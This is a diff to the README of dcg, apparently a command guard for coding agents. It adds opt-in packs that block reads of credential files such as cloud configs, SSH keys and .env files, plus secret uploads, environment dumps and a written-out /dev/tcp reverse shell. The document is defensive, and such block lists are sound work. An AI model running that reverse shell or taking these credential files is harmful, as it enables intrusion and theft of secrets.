@@ -316,11 +316,21 @@ it to `[packs] enabled` — see [Enable More Protection](#enable-more-protection
 - `infrastructure.pulumi` - Protects against destructive Pulumi operations like destroy and up with -y (auto-approve).
 - `infrastructure.terraform` - Protects against destructive Terraform operations like destroy, taint, and apply with -auto-approve.
 
+### Local Credentials Packs
+These packs are opt-in. They apply a *disclosure* policy, the same family as `secret_disclosure`, to local credential files: dcg's default policy leaves reads alone.
+- `local_credentials.cloud_creds` - Opt-in. Blocks reads, copies, deletes and base64 encoding of cloud-provider credentials (`~/.aws/credentials`, `~/.aws/config`, `~/.azure/credentials`, `~/.azure/accessTokens`, gcloud `credentials.db`/`access_tokens.db`, `~/.kube/config`, `~/.docker/config.json`).
+- `local_credentials.env_files` - Opt-in. Blocks reading, sourcing, base64-encoding, copying, moving and deleting project dotenv files (`.env`, `.env.<suffix>`, `.envrc`), including `rm .env` and `mv .env /tmp/x`. Template files (`.env.example`, `.env.sample`, `.env.template`, ...) are exempt per operand, so `cat .env.example` and `cp .env.example .env` stay allowed while `cp .env .env.example` and `cat .env.example .env` are blocked.
+- `local_credentials.private_keys` - Opt-in. Blocks reads, copies, moves, deletes and base64 encoding of SSH/TLS private keys (`id_rsa`, `id_ed25519`, `*.pem`, `*.key`, `*.p12`/`*.pfx`, `*.keystore`/`*.jks`) and `authorized_keys`.
+- `local_credentials.unix_dotfiles` - Opt-in. Blocks reads and copies of credential dotfiles (`.netrc`, `.npmrc`, `.pypirc`, `.gem/credentials`, `.vault-token`, `.pgpass`, `.my.cnf`, `.htpasswd`, `credentials.json`, `secrets.*`, `service-account*.json`); `.gitconfig`, `.curlrc`, `database.{json,yml}` and `.ssh/known_hosts` are Medium (warn unless raised with `[policy.rules]`).
+
+Patterns in `local_credentials.*` and `system.exfiltration` are adapted from [karanb-192/claude-code-hooks](https://github.com/karanb-192/claude-code-hooks) (MIT, (c) 2026 Karan Bansal); see `LICENSES/karanb-192-claude-code-hooks.txt`.
+
 ### System Packs
 - `system.disk` - Protects against destructive disk operations including dd to devices, mkfs, partition table modifications (fdisk/parted), RAID management (mdadm), btrfs filesystem operations, device-mapper (dmsetup), network block devices (nbd-client), and LVM commands (pvremove, vgremove, lvremove, lvreduce, pvmove).
 - `system.permissions` - Protects against dangerous permission changes like chmod 777, recursive chmod/chown on system directories.
 - `system.services` - Protects against dangerous service operations like stopping critical services and modifying init configuration.
 - `system.processes` - Opt-in. Blocks kills that pick their targets by pattern, parent-tree walk or broadcast (`pkill`, `killall`, `kill -1`, pgrep/lsof/ps-fed kill loops, remote pattern kills over ssh, `launchctl bootout gui/<uid>`, `tmux kill-server` and `tmux kill-session`), while kills of recorded PIDs and process groups, and of tmux panes and windows, stay allowed. Meant for machines shared by several coding agents.
+- `system.exfiltration` - Opt-in. Blocks `/proc/<pid>/environ` reads, bare environment dumps (`printenv`, `env`, also piped), secret-file uploads via curl/wget/scp/rsync/nc, and `/dev/tcp`/`/dev/udp` reverse shells (`bash -i >& /dev/tcp/H/P 0>&1`, `exec N<>/dev/tcp/...; sh <&N >&N`). Port probes and plain socket I/O (`echo > /dev/tcp/h/22`, `exec 3<>/dev/tcp/h/80; ... cat <&3`) stay allowed.
 
 When `system.permissions` is enabled, POSIX `chmod`, `chown`, and `chgrp`
 checks use the complete invocation: recursive options can occur after targets
